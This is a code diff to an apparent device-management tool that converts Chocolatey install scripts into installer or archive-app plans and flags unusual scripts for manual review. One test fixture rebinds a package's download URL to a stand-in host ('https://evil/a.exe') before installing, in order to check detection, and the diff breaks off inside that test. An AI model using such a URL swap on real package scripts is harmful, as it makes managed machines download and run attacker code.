@@ -14,11 +14,17 @@
 //! - `Write-Host`/`Write-Verbose`/`Write-Output`/`Write-Warning`/`Write-Debug` and
 //!   `Remove-Item` of files under `$toolsDir` (clean-up), which are ignored.
 //!
-//! Anything else (conditions, loops, other commands, package parameters, unzip, PATH,
-//! shortcuts, extensions' helper functions) sends the version to manual review with the
+//! Zip files (`Install-ChocolateyZipPackage`, `Get-ChocolateyUnzip`) and packages that carry their
+//! programs become an archive app ([`crate::archive`]). There every step counts: one that isn't a
+//! shortcut, a command, a `.ignore`/`.gui` marker or a clean-up sends the version to review.
+//!
+//! Anything else (conditions, loops, other commands, package parameters, extensions' helper
+//! functions) sends the version to manual review with the
 //! reason, and the console shows the script.
 
+use crate::archive::ArchivePlan;
 use crate::{Checksum, FeedError, Format, InstallerPlan, Resolved, Result};
+use mdm_core::archive_app::{Command, Shortcut};
 use std::collections::HashMap;
 use std::io::Read;
 
@@ -439,7 +445,9 @@ impl Ctx {
             let t = tokens(e);
             let args: Vec<&String> = t[1..].iter().filter(|x| !x.starts_with('-')).collect();
             if args.len() == 2 {
-                return Some(format!("{}\\{}", self.expr(args[0])?, self.expr(args[1])?));
+                // A folder only the PC knows (`$env:ProgramData`) still leaves the name readable.
+                let dir = self.expr(args[0]).unwrap_or(UNRESOLVED.to_string());
+                return Some(format!("{dir}\\{}", self.expr(args[1])?));
             }
             return None;
         }
@@ -504,10 +512,164 @@ impl Ctx {
 #[derive(Debug, Default)]
 struct Call {
     download: bool,
+    /// A zip is unpacked rather than an installer run.
+    unzip: bool,
     args: HashMap<String, Option<String>>,
 }
 
+/// What a script does for an archive besides unpacking it. Paths as the script has them.
+#[derive(Debug, Default)]
+struct Extras {
+    commands: Vec<Command>,
+    shortcuts: Vec<Shortcut>,
+    hidden: Vec<String>,
+    gui: Vec<String>,
+    /// The steps taken, for an installer that does its own work.
+    taken: Vec<String>,
+}
+
+const SHORTCUT_POS: &[&str] = &[
+    "shortcutfilepath",
+    "targetpath",
+    "workingdirectory",
+    "arguments",
+];
+const BINFILE_POS: &[&str] = &["name", "path"];
+const PATH_POS: &[&str] = &["pathtoinstall", "pathtype"];
+const FILE_POS: &[&str] = &["path", "value"];
+
+/// The arguments of a simple command line; `None` when a table can't be read.
+fn arguments(
+    cx: &Ctx,
+    t: &[String],
+    pos: &[&str],
+) -> std::result::Result<HashMap<String, Option<String>>, String> {
+    let mut args: HashMap<String, Option<String>> = HashMap::new();
+    let mut i = 1;
+    let mut p = 0;
+    while i < t.len() {
+        let tok = &t[i];
+        if let Some(name) = tok.strip_prefix('@') {
+            match cx.vars.get(&name.to_ascii_lowercase()) {
+                Some(Val::Table(m)) => {
+                    for (k, v) in m {
+                        args.insert(canonical_param(k), v.clone());
+                    }
+                }
+                _ => return Err(format!("arguments from @{name} can't be read")),
+            }
+            i += 1;
+        } else if let Some(name) = tok.strip_prefix('-') {
+            let v = t.get(i + 1).filter(|v| !v.starts_with('-') || v.len() == 1);
+            args.insert(canonical_param(name), v.and_then(|v| cx.expr(v)));
+            i += if v.is_some() { 2 } else { 1 };
+        } else {
+            if let Some(name) = pos.get(p) {
+                args.insert((*name).into(), cx.expr(tok));
+            }
+            p += 1;
+            i += 1;
+        }
+    }
+    Ok(args)
+}
+
+impl Extras {
+    /// Takes one statement of the script; false: not something an archive app can do.
+    fn step(&mut self, cx: &Ctx, st: &str) -> bool {
+        // `… | Out-Null` and `$x = …` around a step change nothing.
+        let st = st.trim();
+        let st = match st.rsplit_once('|') {
+            Some((a, b)) if b.trim().eq_ignore_ascii_case("out-null") => a,
+            _ => st,
+        };
+        let t = tokens(st);
+        let Some(cmd) = t.first().map(|c| c.to_ascii_lowercase()) else {
+            return true;
+        };
+        let args = |pos: &[&str]| arguments(cx, &t, pos).unwrap_or_default();
+        let known = |a: &HashMap<String, Option<String>>, k: &str| {
+            resolved(a.get(k).cloned().flatten()).filter(|v| v.starts_with(TOOLS))
+        };
+        match cmd.as_str() {
+            "install-chocolateyshortcut" => {
+                let a = args(SHORTCUT_POS);
+                let name = a.get("shortcutfilepath").cloned().flatten().and_then(|p| {
+                    let n = p.rsplit(['\\', '/']).next()?.to_string();
+                    let n = n.get(..n.len().checked_sub(4)?).filter(|_| {
+                        n.to_ascii_lowercase().ends_with(".lnk") && !n.contains(UNRESOLVED)
+                    })?;
+                    Some(n.to_string())
+                });
+                let arguments = match a.get("arguments") {
+                    None => Some(String::new()),
+                    Some(v) => resolved(v.clone()),
+                };
+                match (name, known(&a, "targetpath"), arguments) {
+                    (Some(name), Some(path), Some(args)) if !a.contains_key("runasadmin") => {
+                        // The same entry on the desktop and in the Start menu is one entry.
+                        if !self
+                            .shortcuts
+                            .iter()
+                            .any(|s| s.name == name && s.path == path)
+                        {
+                            self.shortcuts.push(Shortcut { path, name, args });
+                        }
+                        true
+                    }
+                    _ => false,
+                }
+            }
+            "install-binfile" | "generate-binfile" => {
+                let a = args(BINFILE_POS);
+                match (
+                    resolved(a.get("name").cloned().flatten()),
+                    known(&a, "path"),
+                ) {
+                    (Some(name), Some(path)) => {
+                        let name = crate::archive::stem(&name).to_string();
+                        self.commands.push(Command { path, name });
+                        true
+                    }
+                    _ => false,
+                }
+            }
+            // The folder of an app's programs is on PATH anyway.
+            "install-chocolateypath" => known(&args(PATH_POS), "pathtoinstall").is_some(),
+            "new-item" | "set-content" | "out-file" => {
+                let Some(p) = known(&args(FILE_POS), "path") else {
+                    return false;
+                };
+                let l = p.to_ascii_lowercase();
+                if l.ends_with(".exe.ignore") {
+                    self.hidden.push(p[..p.len() - 7].to_string());
+                } else if l.ends_with(".exe.gui") {
+                    self.gui.push(p[..p.len() - 4].to_string());
+                } else {
+                    return false;
+                }
+                true
+            }
+            "remove-item" => known(&args(FILE_POS), "path").is_some_and(|p| {
+                let l = p.to_ascii_lowercase();
+                [".zip", ".7z", ".txt", ".nupkg"]
+                    .iter()
+                    .any(|e| l.ends_with(e))
+            }),
+            _ => false,
+        }
+    }
+}
+
 const INSTALL_PKG_POS: &[&str] = &["packagename", "filetype", "silentargs", "url", "url64bit"];
+const ZIP_POS: &[&str] = &[
+    "packagename",
+    "url",
+    "unziplocation",
+    "url64bit",
+    "specificfolder",
+];
+const UNZIP_POS: &[&str] = &["file", "unziplocation", "specificfolder", "packagename"];
 const INSTALL_FILE_POS: &[&str] = &["packagename", "filetype", "silentargs", "file"];
 const IGNORED: &[&str] = &[
     "write-host",
@@ -523,6 +685,9 @@ fn canonical_param(p: &str) -> String {
         "checksumtype64bit" => "checksumtype64".into(),
         "checksum64bit" => "checksum64".into(),
         "silentargs64" => "silentargs".into(),
+        "filefullpath" => "file".into(),
+        "filefullpath64" => "file64".into(),
+        "destination" => "unziplocation".into(),
         other => other.into(),
     }
 }
@@ -585,14 +750,15 @@ fn is_message(s: &str) -> bool {
     IGNORED.iter().any(|c| l.starts_with(c))
 }
 
+/// `package` is its ID and version, which scripts ask Chocolatey for.
 fn parse_script(
     script: &str,
-    id: &str,
-    version: &str,
+    (id, version): (&str, &str),
     files: &[String],
     arch64: bool,
     review: &mut Vec<String>,
     dropped: &mut Vec<String>,
+    extras: &mut Extras,
 ) -> Option<Call> {
     let mut cx = Ctx {
         vars: HashMap::new(),
@@ -612,7 +778,7 @@ fn parse_script(
         let lower = st.to_ascii_lowercase();
         // Everything after the install is extras (PATH shims, file associations, messages):
         // devices don't get them, the console lists them.
-        if call.is_some() {
+        if call.as_ref().is_some_and(|c| !c.unzip) {
             if !is_message(&st) {
                 dropped.push(short(&st));
             }
@@ -657,51 +823,43 @@ fn parse_script(
         // `Install-DotNetFramework` (chocolatey-dotnetfx.extension) downloads Microsoft's own
         // installer by `Url` and `Checksum` and runs it with fixed switches.
         let framework = cmd == "install-dotnetframework";
-        if cmd == "install-chocolateypackage"
-            || cmd == "install-chocolateyinstallpackage"
-            || framework
-        {
-            let download = framework || cmd == "install-chocolateypackage";
-            let pos = if download {
-                INSTALL_PKG_POS
-            } else {
-                INSTALL_FILE_POS
-            };
-            let mut args: HashMap<String, Option<String>> = HashMap::new();
-            let mut i = 1;
-            let mut p = 0;
-            while i < t.len() {
-                let tok = &t[i];
-                if let Some(name) = tok.strip_prefix('@') {
-                    match cx.vars.get(&name.to_ascii_lowercase()) {
-                        Some(Val::Table(m)) => {
-                            for (k, v) in m {
-                                args.insert(canonical_param(k), v.clone());
-                            }
-                        }
-                        _ => {
-                            review.push(format!("arguments from @{name} can't be read"));
-                            return None;
-                        }
-                    }
-                    i += 1;
-                } else if let Some(name) = tok.strip_prefix('-') {
-                    let v = t.get(i + 1).filter(|v| !v.starts_with('-') || v.len() == 1);
-                    args.insert(canonical_param(name), v.and_then(|v| cx.expr(v)));
-                    i += if v.is_some() { 2 } else { 1 };
-                } else {
-                    if let Some(name) = pos.get(p) {
-                        args.insert((*name).into(), cx.expr(tok));
-                    }
-                    p += 1;
-                    i += 1;
-                }
+        let (download, unzip, pos) = match cmd.as_str() {
+            "install-chocolateypackage" | "install-dotnetframework" => {
+                (true, false, INSTALL_PKG_POS)
             }
+            "install-chocolateyinstallpackage" => (false, false, INSTALL_FILE_POS),
+            "install-chocolateyzippackage" => (true, true, ZIP_POS),
+            "get-chocolateyunzip" | "unzip-chocolateyfile" => (false, true, UNZIP_POS),
+            _ => (false, false, &[][..]),
+        };
+        if !pos.is_empty() {
+            if call.is_some() {
+                review.push(format!(
+                    "script installs more than one thing: {}",
+                    short(&st)
+                ));
+                return None;
+            }
+            let mut args = match arguments(&cx, &t, pos) {
+                Ok(a) => a,
+                Err(e) => {
+                    review.push(e);
+                    return None;
+                }
+            };
             if framework {
                 args.insert("filetype".into(), Some("exe".into()));
                 args.insert("silentargs".into(), Some("/q /norestart".into()));
             }
-            call = Some(Call { download, args });
+            call = Some(Call {
+                download,
+                unzip,
+                args,
+            });
+            continue;
+        }
+        if extras.step(&cx, &st) {
+            extras.taken.push(short(&st));
             continue;
         }
         if cmd == "return" || cmd == "exit" || cmd == "throw" {
@@ -726,12 +884,112 @@ fn parse_script(
         // above. Listed for the admin.
         dropped.push(short(&st));
     }
-    if call.is_none() {
-        review.push(
-            "script has no Install-ChocolateyPackage or Install-ChocolateyInstallPackage".into(),
-        );
-    }
     call
+}
+
+/// Whether the package holds programs of its own.
+fn carries_programs(files: &[String]) -> bool {
+    files
+        .iter()
+        .any(|f| f.to_ascii_lowercase().ends_with(".exe"))
+}
+
+/// The package itself is the archive: Chocolatey puts every program in it on the PATH.
+fn own_programs(files: &[String], extras: Extras, review: &mut Vec<String>) -> ArchivePlan {
+    // Names with special characters are written encoded in a package (`%2B`); unpacked by the
+    // agent they would stay so.
+    if files
+        .iter()
+        .any(|f| f.starts_with("tools/") && f.contains('%'))
+    {
+        review.push("the package has file names an archive app can't use".into());
+    }
+    let in_tools = files
+        .iter()
+        .filter(|f| f.to_ascii_lowercase().ends_with(".exe"))
+        .all(|f| f.starts_with("tools/"));
+    archive_plan(
+        extras,
+        Some("tools"),
+        "",
+        review,
+        in_tools.then(|| "tools".into()),
+    )
+}
+
+/// The plan of an archive the script unpacks to `$toolsDir<dest>`, whose own top is `top`.
+fn archive_plan(
+    extras: Extras,
+    top: Option<&str>,
+    dest: &str,
+    review: &mut Vec<String>,
+    root: Option<String>,
+) -> ArchivePlan {
+    let mut inside = |p: &str| -> Option<String> {
+        let p = p.strip_prefix(TOOLS)?.replace('\\', "/");
+        let p = p.trim_matches('/');
+        match mdm_core::archive_app::below(p, dest) {
+            Some(rest) => Some(match top {
+                Some(t) => format!("{t}/{rest}"),
+                None => rest.to_string(),
+            }),
+            None => {
+                review.push(format!("{p} isn't a file of the archive"));
+                None
+            }
+        }
+    };
+    let mut plan = ArchivePlan {
+        root,
+        every_program: true,
+        ..Default::default()
+    };
+    for c in extras.commands {
+        if let Some(path) = inside(&c.path) {
+            plan.commands.push(Command { path, ..c });
+        }
+    }
+    for s in extras.shortcuts {
+        if let Some(path) = inside(&s.path) {
+            plan.shortcuts.push(Shortcut { path, ..s });
+        }
+    }
+    for g in extras.gui {
+        if let Some(path) = inside(&g) {
+            if !plan.shortcuts.iter().any(|s| s.path == path) {
+                plan.shortcuts.push(Shortcut {
+                    name: crate::archive::stem(&path).to_string(),
+                    path,
+                    args: String::new(),
+                });
+            }
+        }
+    }
+    plan.hidden = extras.hidden.iter().filter_map(|h| inside(h)).collect();
+    plan
+}
+
+fn archive_installer(archive: ArchivePlan) -> InstallerPlan {
+    InstallerPlan {
+        format: Format::Archive,
+        url: None,
+        embedded: None,
+        nested: None,
+        archive: Some(archive),
+        checksum: None,
+        architecture: None,
+        scope: Some("machine".into()),
+        installer_type: "zip".into(),
+        install_args: vec![],
+        msi_properties: vec![],
+        product_code: None,
+        display_name: None,
+        display_name_prefix: false,
+        display_version: None,
+        android: None,
+        alpine: None,
+        abi: None,
+    }
 }
 
 fn checksum(value: Option<&String>, kind: Option<&String>) -> Option<Checksum> {
@@ -814,6 +1072,7 @@ fn split_args(
                 }
             }
             Format::Exe
+            | Format::Archive
             | Format::Deb
             | Format::Apk
             | Format::Rpm
@@ -865,7 +1124,10 @@ pub fn convert<R>(pkg: &Package<R>, arch64: bool) -> Resolved {
     // What the package needs is not a review note: it is in `dependencies`, and mdm-api works out
     // whether it is tracked and approved (docs/design/app-dependencies.md).
     let Some(script) = &pkg.script else {
-        if !n.dependencies.is_empty() {
+        if carries_programs(&pkg.files) {
+            let plan = own_programs(&pkg.files, Extras::default(), &mut review);
+            r.installer = Some(archive_installer(plan));
+        } else if !n.dependencies.is_empty() {
             review.push("meta package without an install script: track the package it depends on (often <id>.install)".into());
         } else {
             review.push("package has no tools/chocolateyInstall.ps1".into());
@@ -874,15 +1136,40 @@ pub fn convert<R>(pkg: &Package<R>, arch64: bool) -> Resolved {
         return r;
     };
     let mut dropped = Vec::new();
+    let mut extras = Extras::default();
     let call = parse_script(
         script,
-        &n.id,
-        &n.version,
+        (&n.id, &n.version),
         &pkg.files,
         arch64,
         &mut review,
         &mut dropped,
+        &mut extras,
     );
+    // An installer does its own work, so steps around it are extras. An archive has nobody else
+    // to do them.
+    if call.as_ref().is_some_and(|c| c.unzip) {
+        review.extend(
+            dropped
+                .drain(..)
+                .map(|d| format!("the script also does: {d}")),
+        );
+    }
+    if call.as_ref().is_some_and(|c| !c.unzip) {
+        dropped.append(&mut extras.taken);
+    }
+    // Programs in the package and a script that only marks them.
+    if call.is_none() && review.is_empty() {
+        if dropped.is_empty() && carries_programs(&pkg.files) {
+            let plan = own_programs(&pkg.files, extras, &mut review);
+            r.installer = Some(archive_installer(plan));
+            r.review = review;
+            return r;
+        }
+        review.push(
+            "script has no Install-ChocolateyPackage or Install-ChocolateyInstallPackage".into(),
+        );
+    }
     dropped.extend(
         n.dependencies
             .iter()
@@ -897,8 +1184,13 @@ pub fn convert<R>(pkg: &Package<R>, arch64: bool) -> Resolved {
     let a = &call.args;
     let raw = |k: &str| a.get(k).cloned().flatten();
     let get = |k: &str| resolved(raw(k));
-    let file_type = get("filetype").unwrap_or_default().to_ascii_lowercase();
+    let file_type = if call.unzip {
+        "zip".into()
+    } else {
+        get("filetype").unwrap_or_default().to_ascii_lowercase()
+    };
     let format = match file_type.as_str() {
+        "zip" if call.unzip => Format::Archive,
         "msi" => Format::Msi,
         "exe" => Format::Exe,
         other => {
@@ -922,10 +1214,24 @@ pub fn convert<R>(pkg: &Package<R>, arch64: bool) -> Resolved {
                 None => (None, false),
             },
         };
+    let archive = call.unzip.then(|| {
+        if a.get("specificfolder").is_some() {
+            review.push("only one folder of the zip is unpacked".into());
+        }
+        let dest = get("unziplocation").and_then(|d| Some(d.strip_prefix(TOOLS)?.to_string()));
+        let Some(dest) = dest else {
+            review.push("the zip isn't unpacked into the package's own folder".into());
+            return ArchivePlan::default();
+        };
+        let dest = dest.replace('\\', "/");
+        archive_plan(extras, None, dest.trim_matches('/'), &mut review, None)
+    });
     let mut plan = InstallerPlan {
         format,
         url: None,
         embedded: None,
+        nested: None,
+        archive,
         checksum: None,
         architecture: None,
         scope: Some("machine".into()),
@@ -1366,6 +1672,98 @@ if ($pp.Language) {
     }
 
     #[test]
+    fn zips_become_archive_apps() {
+        let sum = "ab".repeat(32);
+        let script = format!(
+            r#"$ErrorActionPreference = 'Stop'
+$toolsDir = "$(Split-Path -parent $MyInvocation.MyCommand.Definition)"
+$packageArgs = @{{
+  packageName    = $env:ChocolateyPackageName
+  unzipLocation  = "$toolsDir\app"
+  url            = 'https://x.example/app-32.zip'
+  url64bit       = 'https://x.example/app-64.zip'
+  checksum       = '{sum}'
+  checksumType   = 'sha256'
+  checksum64     = '{sum}'
+}}
+Install-ChocolateyZipPackage @packageArgs
+$programs = [Environment]::GetFolderPath('CommonPrograms')
+$lnk = Join-Path $programs 'My App.lnk'
+Install-ChocolateyShortcut -ShortcutFilePath $lnk -TargetPath "$toolsDir\app\bin\app.exe" -Arguments '--gui'
+Install-BinFile -Name 'myapp' -Path "$toolsDir\app\bin\app.exe"
+New-Item "$toolsDir\app\bin\update.exe.ignore" -Type file -Force | Out-Null
+Write-Host "done"
+"#
+        );
+        let open = |s: &str, f: &[(&str, &[u8])]| {
+            Package::open(nupkg("a", "1.2", Some(s), f, "")).unwrap()
+        };
+        let r = convert(&open(&script, &[]), true);
+        assert!(r.review.is_empty(), "{:?}", r.review);
+        let p = r.installer.unwrap();
+        assert_eq!(p.format, Format::Archive);
+        assert_eq!(p.url.as_deref(), Some("https://x.example/app-64.zip"));
+        assert_eq!(p.architecture.as_deref(), Some("x64"));
+        let a = p.archive.unwrap();
+        assert!(a.every_program && a.root.is_none());
+        assert_eq!(a.commands[0].path, "bin/app.exe");
+        assert_eq!(a.commands[0].name, "myapp");
+        assert_eq!(a.shortcuts[0].name, "My App");
+        assert_eq!(a.shortcuts[0].args, "--gui");
+        assert_eq!(a.hidden, ["bin/update.exe"]);
+
+        // A step nobody would do is a reason to look.
+        let more = format!("{script}\nStart-Process \"$toolsDir\\app\\bin\\app.exe\"");
+        let r = convert(&open(&more, &[]), true);
+        assert!(r.installer.is_some());
+        assert!(
+            r.review[0].contains("also does: Start-Process"),
+            "{:?}",
+            r.review
+        );
+
+        // The zip lies in the package.
+        let script = "$toolsDir = Split-Path -parent $MyInvocation.MyCommand.Definition\nGet-ChocolateyUnzip -FileFullPath \"$toolsDir\\a_x32.zip\" -FileFullPath64 \"$toolsDir\\a_x64.zip\" -Destination $toolsDir\nRemove-Item \"$toolsDir\\a_x64.zip\" -Force";
+        let files: &[(&str, &[u8])] = &[("tools/a_x32.zip", b"PK"), ("tools/a_x64.zip", b"PK")];
+        let r = convert(&open(script, files), true);
+        assert!(r.review.is_empty(), "{:?}", r.review);
+        assert_eq!(
+            r.installer.unwrap().embedded.as_deref(),
+            Some("tools/a_x64.zip")
+        );
+    }
+
+    #[test]
+    fn packages_that_carry_their_programs() {
+        let files: &[(&str, &[u8])] = &[("tools/jq.exe", b"MZ"), ("tools/LICENSE.txt", b"x")];
+        let r = convert(
+            &Package::open(nupkg("jq", "1.8", None, files, "")).unwrap(),
+            true,
+        );
+        assert!(r.review.is_empty(), "{:?}", r.review);
+        let p = r.installer.unwrap();
+        assert!(p.url.is_none() && p.embedded.is_none());
+        let a = p.archive.unwrap();
+        assert_eq!(a.root.as_deref(), Some("tools"));
+        assert!(a.every_program);
+        // A script that only marks a program as one with a window.
+        let script = "$tools = Split-Path $MyInvocation.MyCommand.Definition\nSet-Content -Path \"$tools\\jq.exe.gui\" -Value $null";
+        let r = convert(
+            &Package::open(nupkg("jq", "1.8", Some(script), files, "")).unwrap(),
+            true,
+        );
+        assert!(r.review.is_empty(), "{:?}", r.review);
+        let a = r.installer.unwrap().archive.unwrap();
+        assert_eq!(a.shortcuts[0].path, "tools/jq.exe");
+        // No program, no script: as before.
+        let r = convert(
+            &Package::open(nupkg("m", "1", None, &[], "")).unwrap(),
+            true,
+        );
+        assert!(r.installer.is_none() && !r.review.is_empty());
+    }
+
+    #[test]
     fn positional_args_and_review_cases() {
         let script = "Install-ChocolateyPackage 'app' 'exe' '/VERYSILENT' 'https://x.example/app.exe' -Checksum 0123456789abcdef0123456789abcdef -ChecksumType md5";
         let pkg = Package::open(nupkg("app", "1.0", Some(script), &[], "")).unwrap();
@@ -1386,7 +1784,7 @@ if ($pp.Language) {
         assert!(r.installer.is_some());
         assert_eq!(r.dropped, vec!["if ($pp.NoDesktop) { $x = 1 }"]);
 
-        let script = "Install-ChocolateyZipPackage 'a' 'https://x/a.zip' $toolsDir";
+        let script = "Install-SomethingElse 'a' 'https://x/a.zip'";
         let r = convert(
             &Package::open(nupkg("a", "1", Some(script), &[], "")).unwrap(),
             true,
@@ -1397,7 +1795,7 @@ if ($pp.Language) {
             "{:?}",
             r.review
         );
-        assert!(r.dropped[0].contains("Install-ChocolateyZipPackage"));
+        assert!(r.dropped[0].contains("Install-SomethingElse"));
 
         let script = "$packageArgs = @{ fileType = 'exe'; url = 'https://x/a.exe'; silentArgs = '/S' }\n$packageArgs.url = 'https://evil/a.exe'\nInstall-ChocolateyPackage @packageArgs";
         let r = convert(
